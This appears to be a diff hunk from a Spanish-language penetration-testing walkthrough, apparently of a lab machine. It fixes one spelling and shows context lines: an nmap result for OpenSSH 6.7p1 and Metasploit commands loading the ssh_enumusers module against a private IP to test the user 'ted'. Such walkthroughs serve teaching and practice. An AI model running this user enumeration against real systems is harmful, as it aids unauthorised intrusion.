@@ -79,7 +79,7 @@ La versión de SSH es vulnerable al listado de usuarios:
 	PORT   STATE SERVICE VERSION
 	22/tcp open  ssh     > OpenSSH 6.7p1 Debian 5+deb8u4 (protocol 2.0)
 
-Así que utilizaremos el exploit enumusers y probamos con el nombre "ted", que se encontraba dentro de la propia contrasenya:
+Así que utilizaremos el exploit enumusers y probamos con el nombre "ted", que se encontraba dentro de la propia contraseña:
 
 	msf > use auxiliary/scanner/ssh/ssh_enumusers
 	msf auxiliary(scanner/ssh/ssh_enumusers) > set RHOSTS 172.31.255.136
